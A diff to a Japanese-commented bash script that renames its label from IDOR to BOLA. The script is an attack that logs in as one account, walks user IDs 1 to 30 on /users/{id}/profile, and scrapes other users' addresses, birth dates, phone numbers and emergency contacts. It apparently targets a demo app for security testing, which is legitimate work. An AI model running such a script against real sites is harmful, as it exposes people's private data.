@@ -1,5 +1,5 @@
 #!/bin/bash
-# IDOR: 他ユーザーの個人情報ページを不正閲覧
+# BOLA: 他ユーザーの個人情報ページを不正閲覧
 # /users/{id}/profile は本人のみ閲覧を想定しているが所有者チェックがないため
 # ログイン済みなら誰でも他人のIDを指定してアクセスできる。
 
@@ -9,7 +9,7 @@ CREDS="${ATTACKER_CREDS:-hanako.tanaka@email.demo.nrkk.technology:password}"
 EMAIL=$(echo "$CREDS" | cut -d: -f1)
 PASS=$(echo "$CREDS" | cut -d: -f2-)
 
-log "=== IDOR: 個人情報ページ不正閲覧 ==="
+log "=== BOLA: 個人情報ページ不正閲覧 ==="
 log "攻撃者アカウント: $EMAIL"
 login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
@@ -61,7 +61,7 @@ for id in $(seq 1 30); do
         MOBILE=$(echo "$BODY"  | grep -A1 "携帯電話" | grep -oP '<dd[^>]*>\K[^<]+' | head -1 | xargs)
         EMERG=$(echo "$BODY"   | grep -A1 "緊急連絡先 氏名" | grep -oP '<dd[^>]*>\K[^<]+' | head -1 | xargs)
 
-        ok "IDOR成功: /users/$id/profile (${OWNER_NAME:-不明} / ${OWNER_EMAIL:-不明})"
+        ok "BOLA成功: /users/$id/profile (${OWNER_NAME:-不明} / ${OWNER_EMAIL:-不明})"
         [ -n "$ADDRESS" ] && ok "  住所: $ADDRESS"
         [ -n "$BIRTH"   ] && ok "  生年月日: $BIRTH"
         [ -n "$MOBILE"  ] && ok "  携帯電話: $MOBILE"
@@ -72,4 +72,4 @@ for id in $(seq 1 30); do
 done
 
 ok "スキャン完了: $FOUND 件の他ユーザー個人情報ページにアクセス成功"
-log "IDOR 攻撃完了"
+log "BOLA 攻撃完了"
